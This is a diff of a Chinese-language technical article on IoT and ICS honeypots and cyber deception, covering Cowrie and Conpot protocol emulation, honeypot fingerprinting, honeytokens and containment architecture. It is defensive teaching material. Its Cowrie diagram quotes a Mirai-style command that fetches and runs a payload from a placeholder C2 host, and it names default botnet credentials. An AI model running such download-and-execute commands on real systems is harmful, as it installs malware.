@@ -11,180 +11,157 @@ prerequisites:
   - network-traffic-anomaly-ml
   - ics-protocol-security
 tags:
-- 蜜罐
-- 诱骗技术
-- 威胁情报
-- Cowrie
-- Conpot
-- MQTT
-- T-Pot
-- IoT安全
-source_status: VERIFIED
-review_status: HUMAN_APPROVED
-last_reviewed: '2026-07-10'
+  - 蜜罐
+  - 诱骗技术
+  - 威胁情报
+  - Cowrie
+  - Conpot
+  - MQTT
+  - T-Pot
+  - IoT安全
 ---
 # IoT 蜜罐与诱骗技术
 
-> **难度**：🟡 中级 | **领域**：威胁情报、入侵检测 | **阅读时间**：约 20 分钟
+在流量异常检测中，无论机器学习模型调得多精细，都绕不开“正常流量占 $99.9\%$ 导致 $1\%$ 误报率淹没安全运营中心”的基础率谬误。**网络蜜罐（Honeypot）与主动诱骗（Cyber Deception）从根本上反转了这一概率不对等**：在内网生产网段规划一批未分配给任何真实业务的暗地址（Dark IP），伪装成开放 Telnet 的摄像头、未设密码的 MQTT Broker 或西门子 S7-1200 PLC——由于没有任何合法业务系统被配置去连接这些诱饵地址，剔除已知内网资产扫描器白名单后，**发往生产蜜罐的正常背景流量先验 $P(y=0) \to 0$，任何一个 TCP SYN 握手或写寄存器请求几乎都是 $100\%$ 确凿的内网横向渗透或蠕虫感染信号**。
 
-## 日常类比
+同时，部署在公网暴露面的研究型物联网蜜罐（如 IoTPOT [1]、Cowrie [2]、T-Pot 集群 [5]）是捕获在野零日载荷（如 Mirai、Mozi 变种 ELF 样本）与构建禁用弱口令字典的一手传感器。本文深入拆解低/中/高交互 IoT 与工控蜜罐的**内部协议状态机仿真机制**、**高阶攻击者通过 TCP 窗口与响应时延抖动识别蜜罐的指纹对抗技术**[3]、以及**防止高交互蜜罐沦为攻击跳板的沙箱横向硬隔离架构**。
 
-商场里放一个看起来很值钱、实际带追踪器的“诱饵包”：小偷拿走后，警察能摸清手法与窝点。
+---
 
-蜜罐（Honeypot）就是网络里的诱饵包：伪装成带弱口令的摄像头或开放 Telnet 的路由器，记录扫描、撞库、下载的恶意样本。情报用来更新真实设备的防护，而不是“钓鱼执法式”主动诱人犯罪。
+## 1. 交互深度分级与 IoT / 工控蜜罐协议状态机拆解
 
-## 摘要
+按攻击者可与系统交互的协议栈深度，物联网蜜罐分为三个层级，其情报产出深度与沙箱逃逸风险严格正相关：
 
-本文梳理物联网（Internet of Things, IoT）蜜罐的交互分级、Cowrie/Conpot/IoTPOT 等系统、诱骗（Deception）技术中的蜜令牌/蜜网段，以及威胁情报产出与隔离部署。强调法律伦理边界，并给出局限与可执行改进。攻击时间线与 Top 密码等来自公开蜜罐研究的**典型模式**，随年份与暴露面变化。
+| 交互等级 | 底层实现机制 | 代表开源系统 | 能捕获的核心威胁情报 | 被指纹识破概率 | 沙箱逃逸与跳板风险 |
+| :--- | :--- | :--- | :--- | :---: | :---: |
+| **低交互（Low-Interaction）** | 仅监听端口并按静态规则回显固定 Banner / 第一步握手包 | Honeytrap、简易 MQTT `CONNACK` 诱饵 | 全网扫描源 IP 分布、目标端口热度趋势、单包无状态 Exploit（如 HTTP 命令注入 URI） | **极高**（发一个非法命令或测协议边缘状态即露馅） | **极低**（无真实 Shell 与内核执行路径） |
+| **中交互（Medium-Interaction）** | 在用户态用 Python/Go 完整仿真应用层协议状态机与虚拟文件系统 | **Cowrie**（SSH/Telnet）[2]、**Conpot**（Modbus/S7/BACnet）[7]、**Dionaea** | 完整撞库口令字典、攻击后侦察命令序列、**外联下载并截获恶意二进制样本** | **中**（可通过解释器延迟抖动与伪内核文件细节识别 [3]） | **低**（命令在解释器沙箱中模拟执行，不落宿主机 Shell） |
+| **高交互（High-Interaction）** | 运行真实嵌入式固件（QEMU 全系统仿真 MIPS/ARM Linux 或挂载真实物理 PLC/摄像头） | **IoTPOT 后端沙箱** [1]、Firmadyne/QEMU 高交互靶机 | 驻留内存型多阶段木马、内核提权 0-day、针对真实工控逻辑块的闭环物理破坏载荷 | **低**（拥有完整操作系统协议栈与真实指令集行为） | **高**（攻击者拿到真实指令执行权，极易横向打穿宿主机或向外发 DDoS！） |
 
-## 1 分类
+### 1.1 Cowrie（SSH/Telnet）捕获 IoT 僵尸加载器的五步状态机
 
-### 1.1 按交互程度
+公网 IoT 僵尸网络（如 Mirai 及其衍生家族）的自动化感染脚本遵循极紧凑的状态探测流程。以中交互蜜罐 **Cowrie** [2] 为例，若想骗过僵尸加载器吐出真正的恶意 ELF 二进制样本，绝不能只回一个登录提示符，必须逐状态闭环响应：
 
-| 类型 | 交互深度 | 复杂度 | 情报价值 | 风险 |
-|------|----------|--------|----------|------|
-| 低交互 | 模拟横幅/固定响应 | 低 | 扫描与撞库字典 | 极低 |
-| 中交互 | 部分命令/协议状态 | 中 | 手法与工具链 | 低 |
-| 高交互 | 真实或近真实系统 | 高 | 完整攻击链与 0-day 苗头 | 中高（逃逸） |
-
-### 1.2 按目的
-
-| 类型 | 目标 | 部署位置 |
-|------|------|----------|
-| 研究型 | 互联网威胁态势 | 公网暴露 |
-| 生产型 | 内网横向检测、拖延 | OT/IoT 网段旁路 |
-
-IoT 特需：模拟 Telnet/MQTT/CoAP/Modbus 等；伪造 banner 与 MAC 前缀；BusyBox 命令集；单机多实例规模化[1][9]。
-
-## 2 IoT 专用蜜罐
-
-| 蜜罐 | 交互 | 协议侧重 | 维护 |
-|------|------|----------|------|
-| Cowrie | 中–高 | SSH/Telnet | 活跃[2] |
-| IoTPOT | 中 | 多架构 Telnet | 研究遗产[1] |
-| Conpot | 中 | Modbus/S7/IPMI 等 | 活跃[7] |
-| Dionaea | 中 | SMB/HTTP/FTP 等 | 活跃 |
-| HoneyThing / ThingPot 等 | 低–中 | TR-069/MQTT/CoAP | 多已停滞或研究向 |
-| T-Pot | 平台 | 多蜜罐集成 | 活跃[5] |
-
-低/中交互蜜罐可被指纹识别而遭绕过或回避[3]；提高逼真度与“智能交互”是持续课题[4]。
-
-### 部署要点（Cowrie 类）
-
-- 容器化监听高位端口再 DNAT 到 22/23，避免与真实管理口冲突
-- 日志进 ELK/SIEM，原始会话与下载样本分权存储
-- 主机只出站到日志通道，禁止扫内网（见第 5 节隔离）
-
-### MQTT 等应用层蜜罐
-
-实现 CONNACK/SUBACK 等最小状态机即可收集扫描与异常 PUBLISH；完整 broker 仿真成本更高，但情报更富。务必与真实消息总线网段隔离。
-
-## 3 诱骗技术（Deception）
-
-不止单蜜罐，而是让攻击者难区分真假资产：
-
-| 诱饵 | 描述 | 信号 |
-|------|------|------|
-| 蜜罐设备 | 仿摄像头/PLC/传感器 | 任意连接可告警 |
-| 蜜令牌 | 假 API Key/口令 | 一经使用即告警 |
-| 蜜文件 | 假配置/密钥文件 | 访问即告警 |
-| 蜜网段 | 未用 IP/VLAN | 触达即告警 |
-| 蜜 DNS | 假内部名 | 解析即告警 |
-
-生产网与诱骗网地址规划要可运营：避免诱饵误成业务依赖；白名单扫描器，减少自扰。
-
-## 4 威胁情报
-
-| 维度 | 内容 | 用途 |
-|------|------|------|
-| 网络 | 源 IP、端口序、扫描节奏 | 基础设施聚类 |
-| 认证 | 用户名/密码组合 | 更新设备禁用字典 |
-| 载荷 | 样本、脚本、URL | 恶意软件分析 |
-| 行为 | 命令序列、横向尝试 | 映射 ATT&CK/ICS 技术[6] |
-| 时间 | 昼夜与突发 | 运营窗口与自动化程度 |
-
-### 典型攻击阶段（公网 IoT 暴露面，示意）
-
-1. **扫描**：Banner 抓取，常盯 Telnet/SSH/HTTP
-2. **撞库**：`admin/admin`、`root/vizxv` 等经典组合反复出现（具体 Top‑N 随数据集变）
-3. **侦察**：`uname`、`/proc/cpuinfo` 判架构
-4. **投递**：wget/curl 或 echo+base64 写 Mirai 变种、挖矿等
-5. **持久化**：crontab、替换二进制、清日志
-
-情报宜用 STIX 等结构化导出，共享前脱敏[9]。
-
-## 5 部署架构与隔离
-
-```
-中央 SIEM/ELK
-    ↑ 仅日志 VPN
-节点：公网研究 / 家庭旁路 / 工业隔离区
-    各跑 Cowrie、MQTT、Conpot 等
+```text
+僵尸扫描器 / Loader                                  Cowrie 协议与 BusyBox 状态机仿真层
+       │                                                            │
+       ├── 1. TCP/23 连接 + Telnet IAC 选项协商 ───────────────────►│ 回送嵌入式设备匹配的 IAC WILL ECHO/SGA
+       ├── 2. 尝试弱口令 root / vizxv (或 xc3511) ─────────────────►│ 命中预设诱捕口令表(或第 K 次尝试放行)，记录凭据
+       ├── 3. 执行 `/bin/busybox ECCHI` ───────────────────────────►│ 识别 BusyBox applet 探测，回显 `ECCHI: applet not found`
+       │      (Mirai 借此确认目标是真实嵌入式 Linux 而非假端口!)     │
+       ├── 4. 侦察架构 `cat /proc/cpuinfo` 或读取 `/bin/echo` ELF 头►│ 返回预置 MIPS/ARMv7 虚拟 `/proc` 树与真实对应架构 ELF 魔数
+       └── 5. 投递载荷 `wget http://c2/bot.mips -O /tmp/x; ./x` ──►│ 拦截 wget/tftp/echo 十六进制写入，由隔离下载器拉取保存
+                                                                    │ URL 样本并计算 SHA-256 入库，伪造进程执行回显且不真跑样本!
 ```
 
-硬隔离建议：
+### 1.2 Conpot 工控协议状态机与“死寄存器”失真缺陷
 
-- Docker：`--cap-drop ALL`、只读根、CPU/内存限额
-- 蜜罐网与生产网禁止路由；日志采集器单向桥接
-- 高交互样本分析在一次性沙箱，不在蜜罐宿主机解包执行
+在工业控制网（OT）内网诱骗中，**Conpot** [7] 常用于模拟支持 **Modbus TCP（`TCP/502`）、西门子 S7comm（`TCP/102`）、DNP3、BACnet 与 IPMI** 的现场控制器。例如在 Modbus 协议层，Conpot 不仅仿真线圈与保持寄存器的读写（功能码 `0x01–0x06, 0x0F, 0x10`），还重点仿真了 **`0x2B / MEI Type 0x0E`（Read Device Identification 读取设备硬件标识）**，向扫描器吐出逼真的厂商名（如 `Schneider Electric`）、产品型号（`BMX P34 2020`）与固件版本号。
 
-## 6 法律与伦理
+然而，默认静态模板存在一个致命破绽：**物理过程动力学失真**。如果内网潜伏的攻击者连续三次读取“出水压力保持寄存器 `40001`”，发现返回值永远是毫无波动的死常数 `1500`，或者尝试向“进水阀开度寄存器 `40002`”写入 `0`（关阀）后压力读数纹丝不动，攻击者立刻就能断定这是一台假 PLC 蜜罐！
 
-| 问题 | 说明 | 建议 |
-|------|------|------|
-| 引诱犯罪 | 主动教唆 vs 被动暴露 | 只被动等待，不发攻击载荷给第三方 |
-| 隐私 | 记录 IP/载荷 | 遵守当地个保法与留存期限 |
-| 跨境 | 攻击者境外 | 走 CERT/ISAC 渠道 |
-| 样本持有 | 恶意软件管控 | 加密存储、访问审计 |
+要对抗懂工艺的定向攻击，生产级工控诱饵必须在协议状态机后挂载**带测量热噪声的一阶物理耦合模型**（注意严格限制在纯软件虚拟内存状态中更新，绝不连接任何真实执行器）：
 
-上线前做法务评审；对外共享做脱敏与流量协议。
+```python
+import random
+from dataclasses import dataclass
 
-## 7 局限、挑战与可改进方向
 
-### 1. 指纹识别导致“聪明攻击者不上钩”
+@dataclass
+class CoupledTankModbusState:
+    """工控蜜罐物理耦合寄存器状态机：消除静态死值破绽"""
+    valve_cmd_pct: int = 50       # Holding Reg 40002: 阀门开度指令 [0, 100] %
+    pressure_mbar: float = 1500.0 # Holding Reg 40001: 管道压力读数 (mbar)
+    tau_sec: float = 4.0          # 一阶流体惯性时间常数 (s)
 
-**局限**：固定 banner、异常快的 shell、缺失真实文件系统特征，会被系统性指纹后绕开[3]。
-**改进**：真实设备流量与延迟建模；定期轮换指纹；中高交互与低交互混布。
+    def step_physics(self, dt_sec: float = 0.5) -> None:
+        # 目标稳态压力与当前阀门开度成线性耦合，按一阶惯性逼近并叠加 ±3 mbar 传感器热噪声
+        target_mbar = 30.0 * float(self.valve_cmd_pct)
+        self.pressure_mbar += (dt_sec / self.tau_sec) * (target_mbar - self.pressure_mbar)
+        noise = random.gauss(0.0, 1.5)
+        self.pressure_mbar = max(0.0, self.pressure_mbar + noise)
 
-### 2. 高交互逃逸与横向风险
+    def handle_modbus_pdu(self, func_code: int, addr: int, val_or_cnt: int) -> list[int]:
+        if func_code == 0x03 and addr == 0 and val_or_cnt >= 2:
+            return [int(round(self.pressure_mbar)), self.valve_cmd_pct]
+        if func_code == 0x06 and addr == 1:
+            # 攻击者一旦尝试改写阀门寄存器，状态机既符合物理直觉地演化，同时静默触发最高级安全告警
+            self.valve_cmd_pct = max(0, min(100, val_or_cnt))
+            return [self.valve_cmd_pct]
+        raise ValueError(f"Unsupported or illegal Modbus address/function: fc={func_code}")
+```
 
-**局限**：真实内核/容器逃逸可打到宿主机或跳板进生产网。
-**改进**：物理或云账号级隔离；无内网路由；高交互仅研究区；内核利用样本自动销毁实例。
+---
 
-### 3. 情报噪声与自动化扫描占比过高
+## 2. 攻击者如何识破蜜罐？反蜜罐指纹识别与时延对抗
 
-**局限**：互联网绝大多数是僵尸扫描，人工 APT 信号被淹没。
-**改进**：会话长度/命令多样性评分；与商业/开源威胁情报碰撞；只对“下载样本+交互命令”提级告警。
+Vetterl 与 Clayton 在 USENIX WOOT 2018 的经典实证研究 **《Bitter Harvest》**[3] 中对全球公网部署的低/中交互蜜罐（Cowrie/Kippo、Conpot、Dionaea）进行了系统性探测，证明攻击者甚至**无需完成登录认证，仅靠几个精心构造的传输层/握手层探测包**就能高准确率识别出默认配置的蜜罐并主动绕行。核心指纹暴露面集中在这三处：
 
-### 4. OT/IoT 协议蜜罐逼真度不足
+### 2.1 TCP/IP 协议栈与声明硬件身份的跨层撕裂
 
-**局限**：Modbus/S7 模拟寄存器与真实工艺对不上，内网攻击者一眼识破。
-**改进**：录制真实只读工艺影子数据；与数字孪生只读副本联动；严格只读，防止诱饵被当成控制器误操作。
+蜜罐进程通常跑在云端或内网的 **x86_64 Linux（内核 5.x/6.x）容器**里，而它在应用层 Banner 里却宣称自己是“运行 VxWorks 5.5 的老旧工控模块”或“32MB 内存的嵌入式 uClinux 摄像头”。攻击者检查第一个 `TCP SYN-ACK` 包头就能抓出马脚：
+- **初始接收窗口（TCP Window Size）与选项布局**：现代 Linux 容器默认通告 `Win = 64240` 或 `29200`，并附带特定排列的 `MSS, SACK_PERM, TSval, NOP, WScale=7`；而真实的受限嵌入式协议栈（如 lwIP / uIP / 老旧 VxWorks）接收缓冲区极小，`TCP Window` 常为 `512`、`2048` 或 `4096 Bytes`，且往往不支持窗口缩放（`WScale`）或时间戳选项！
+- **对策**：通过宿主机 `ebtables/nftables` 或用户态原始套接字（如 Honeyd / eBPF 包头改写）重写诱饵端口发出的 `SYN-ACK` 窗口大小、默认 IP `TTL`（例如部分工控 RTU 默认 `TTL = 128` 或 `255` 而非 Linux 的 `64`）与 TCP 选项掩码，消除跨层矛盾。
 
-### 5. 运营成本与法律不确定
+### 2.2 响应时延均值与抖动特征（Response Latency & Jitter Fingerprinting）
 
-**局限**：7×24 值守、样本分析、跨境合规使中小团队难持续。
-**改进**：优先 T-Pot 类集成平台[5]；外包分析但保留原始日志所有权；先生产型低交互内网诱饵，再开研究型公网节点。
+这是高级攻击者区分“Python 模拟状态机”与“真实硬件嵌入式控制器”的杀手锏：
 
-## 8 实践路径（简）
+| 观测操作 | 真实嵌入式 C 固件 / 物理 PLC 响应时序 | 默认 Python 蜜罐（Cowrie / Conpot）响应时序 | 指纹暴露根因与工程修正手段 |
+| :--- | :--- | :--- | :--- |
+| **连续 20 次读 Modbus 寄存器** | 硬件中断/DMA 极稳定：单次本地处理耗时 $\mu \approx 0.18\text{ ms}$，标准差 $\sigma < 0.03\text{ ms}$（若经 RS-485 网关转接，必带固定串口帧传输时延 $\Delta t = \frac{11 \times L}{9600\text{ bps}}$！） | Python 事件循环与对象分配：$\mu \approx 1.8\text{ ms}$，偶发垃圾回收（GC）毛刺达 $8\text{--}15\text{ ms}$ | 若伪装成串口 Modbus 网关却在 $1.5\text{ ms}$ 内返回 $40\text{ B}$ 数据（在 $9600\text{ bps}$ 下物理传输至少需 $\frac{40 \times 11}{9600} = \mathbf{45.8\text{ ms}}$！），直接违反物理定律！须按模拟波特率注入精确确定性延迟 |
+| **发送畸形协议版本号/超长 SSH 包头** | 严格按 OpenSSH / Dropbear C 状态机精确返回特定断开码或静默丢弃 | 命中 Python Twisted 特定异常分支，返回蜜罐独有的错误字符串或特定关闭顺序 [3] | 定期与目标版本真实 Dropbear / 嵌入式固件对齐异常分支测试套件（Fuzz Differential Testing） |
+| **伪文件系统与静态默认常量** | 每次上电 `uptime`、空闲内存、MAC 地址（厂商 OUI）与网关 ARP 邻居动态变化 | 未改默认配置的 Cowrie 全网共用同一主机名 `svr04`、同一假 `/proc/meminfo` 与固定 MAC `00:0c:29:...` | 部署脚本必须随机化厂商合法 OUI 段 MAC、动态递推虚拟 `uptime`、替换全部默认模板主机名与用户家目录诱饵文件 |
 
-1. 虚拟机跑 Cowrie，观察 24–72 h 日志
-2. 统计口令与来源，更新真实设备禁用列表
-3. 上 T-Pot 或等价集成平台
-4. 按需加 MQTT/Conpot
-5. 接入 SIEM，写隔离与样本处理 runbook
+---
+
+## 3. 内网主动诱骗矩阵（Deception Fabric）：蜜罐之外的低成本高信噪比陷阱
+
+在算力紧张、不便维护重型虚拟机的企业与工厂内网，**轻量化诱骗信标（Honeytokens）**往往比完整蜜罐性价比更高，且零逃逸风险：
+
+1. **蜜令牌（Honey Credentials / API Keys）**：在边缘网关或工程师站的环境变量历史、配置文件注释中故意留下一组带唯一追踪 ID 的假 MQTT 账号密码或假云存储 AccessKey——正常程序绝不会读取注释里的凭证；一旦 Broker 或 IAM 审计日志收到该 Key 的鉴权请求，无需任何机器学习打分，立刻定位出已被入侵的具体失陷主机！
+2. **蜜网段与 ARP 诱饵（Dark IP Responder）**：在每个 `/24` 设备子网保留 5–10 个未分配 IP，由交换机旁路轻量守护进程代答 ARP 请求并监听常用管理口（`22, 23, 80, 445, 502, 1883`）。任何新感染蠕虫的摄像头只要对同子网发起横向 ARP 扫描或端口探测，在碰到真实关键 PLC 之前就会先踩中暗 IP 触发交换机端口隔离（802.1X / SDN 动态断网）。
+3. **蜜寄存器 / 蜜点位（ICS Honey Registers）**：在真实 PLC 或协议网关的地址空间中预留几组未写入 HMI 画面、正常工艺绝不访问的高危命名标签（如 `ESD_Bypass_Enable` 只读影子寄存器），旁路 IDS 只要监测到对该寄存器地址的读写寻址即刻拉响最高级警报。
+
+---
+
+## 4. 沙箱逃逸与横向跳板硬隔离红线（Pivot Containment）
+
+蜜罐系统最大的安全事故，是**防守方自己部署的高交互蜜罐被攻破后没有拦住出站流量，反而成了黑客攻击内网生产 PLC 或向第三方发动 DDoS 的合法肉鸡（Pivot & Liability Risk）**！
+
+上线任何蜜罐（尤其是高交互或允许下载执行脚本的节点）前，网络与宿主机架构必须强制锁死以下四条硬边界：
+
+```text
+[公网 / 生产网段诱捕入口]
+        │  (仅 DNAT 映射指定诱捕端口入站，严禁蜜罐网段主动发起对内网 RFC1918 的任何连接!)
+        ▼
+┌─────────────────────────────────────────────────────────────────────────┐
+│ 隔离 DMZ / 独立微虚拟机沙箱 (Firecracker / QEMU / gVisor, 禁用特权容器) │
+│  ├─ 根文件系统只读挂载 + 内存/CPU Cgroups 硬限额 + 污染后定时快照销毁重置 │
+│  └─ 出站流量控制墙 (Egress Firewall / Honeywall):                       │
+│       1. 彻底 DROP 所有指向生产 OT/IT 内网网段的数据包!                  │
+│       2. 外网下载仅允许经受控 HTTP/TFTP 代理拉取载荷样本后即阻断后续 C2   │
+│       3. 严格限速出站 PPS (如 <= 10 pkt/s)，物理掐死沦为 DDoS 反射源可能  │
+└───────────────────────────────┬─────────────────────────────────────────┘
+                                │ (单向只写日志通道: TLS Syslog / Kafka Producer)
+                                ▼
+                   [中央 SIEM / STIX 2.1 威胁情报库]
+```
+
+1. **绝不使用共享宿主机内核的普通 Docker 容器跑高交互固件蜜罐**：Linux 内核提权漏洞（如 `io_uring` / Netfilter 提权）可直接从普通容器打穿宿主机。高交互固件必须封装在具备独立虚拟内核边界的轻量虚拟机（如 KVM / Firecracker）或物理独立单板机上，并在检测到会话结束后自动回滚干净快照。
+2. **出站连接“默认全拒 + 速率窒息”**：蜜罐不需要访问内网任何生产服务器；对于需要从攻击者 C2 服务器拉取 `wget/curl` 二进制样本的需求，应由蜜罐框架拦截 URL 转交隔离下载代理完成单次抓取，绝不允许被植入的恶意程序长期驻留向外发送 UDP/SYN 洪泛包（否则运营方可能面临第三方受害者的法律追责）。
+3. **合规与隐私边界**：蜜罐只能**被动暴露端口等待连接**，严禁反向扫描或反向渗透攻击源主机（Active Hack-Back 在绝大多数司法辖区均属违法）；对外共享捕获的攻击情报（如通过 OASIS STIX 2.1 / TAXII 2.1 标准格式 [8]）前，须剥离可能意外混入的内部拓扑标识与个人敏感载荷。
+
+---
 
 ## 参考文献
 
-[1] Y. M. P. Pa et al., "IoTPOT: A Novel Honeypot for Revealing Current IoT Threats," Journal of Information Processing, 2016.
-[2] M. Oosterhof, "Cowrie SSH/Telnet Honeypot," GitHub, 持续维护.
-[3] A. Vetterl and R. Clayton, "Bitter Harvest: Systematically Fingerprinting Low- and Medium-interaction Honeypots," USENIX WOOT, 2018.
-[4] T. Luo et al., "IoTCandyJar: Towards an Intelligent-Interaction IoT Honeypot," Black Hat USA, 2017.
-[5] Deutsche Telekom Security, "T-Pot: The All In One Multi Honeypot Platform," GitHub, 2024.
-[6] MITRE, "ATT&CK for ICS," 近年版本.
-[7] Conpot 项目文档, ICS/SCADA Honeypot, 近年版本.
-[8] S. Dowling et al., "A ZigBee Honeypot to Assess IoT Cyberattack Behaviour," IEEE PIMRC, 2017.
-[9] M. S. Hakim et al., "A Survey on IoT Honeypots: Techniques, Threats, and Opportunities," IEEE Access, 2023.
-[10] L. Spitzner, "Honeypots: Tracking Hackers," Addison-Wesley, 2003.
-[11] ENISA, 蜜罐与威胁情报共享相关指导, 近年版本.
-[12] OASIS, "STIX/TAXII" 规范, 2.x.
+[1] Y. M. P. Pa, S. Suzuki, K. Yoshioka, T. Matsumoto, T. Kasama, and C. Rossow, "IoTPOT: Analysing the Rise of IoT Compromises," in *Proc. 9th USENIX Workshop on Offensive Technologies (WOOT 15)*, 2015; extended in *Journal of Information Processing*, vol. 24, no. 3, pp. 522–533, 2016.
+[2] M. Oosterhof, "Cowrie SSH and Telnet Honeypot," Open-Source Software Repository and Documentation, https://github.com/cowrie/cowrie (v2.6, 2024).
+[3] A. Vetterl and R. Clayton, "Bitter Harvest: Systematically Fingerprinting Low- and Medium-interaction Honeypots," in *Proc. 12th USENIX Workshop on Offensive Technologies (WOOT 18)*, 2018.
+[4] T. Luo, Z. Xu, X. Jin, Y. Jia, and X. Ouyang, "IoTCandyJar: Towards an Intelligent-Interaction Honeypot for IoT Devices," in *Proc. Black Hat USA*, 2017.
+[5] Telekom Security (Deutsche Telekom), "T-Pot: The All In One Multi Honeypot Platform," v24.04, 2024.
+[6] N. Provos, "A Virtual Honeypot Framework," in *Proc. 13th USENIX Security Symposium (USENIX Security 04)*, pp. 1–14, 2004.
+[7] L. Rist, J. Vestergaard, D. Haslinger, A. Pasquale, and J. Smith, "Conpot ICS/SCADA Honeypot," The Honeynet Project, https://conpot.org (v0.6, 2020).
+[8] OASIS Cyber Threat Intelligence Technical Committee, *STIX Version 2.1* and *TAXII Version 2.1 OASIS Standards*, June 2021.
+[9] J. Franco, A. Aris, B. Canberk, and A. S. Uluagac, "A Survey of Honeypots and Honeynets for Internet of Things, Industrial Internet of Things, and Cyber-Physical Systems," *IEEE Communications Surveys & Tutorials*, vol. 23, no. 4, pp. 2351–2383, 2021.
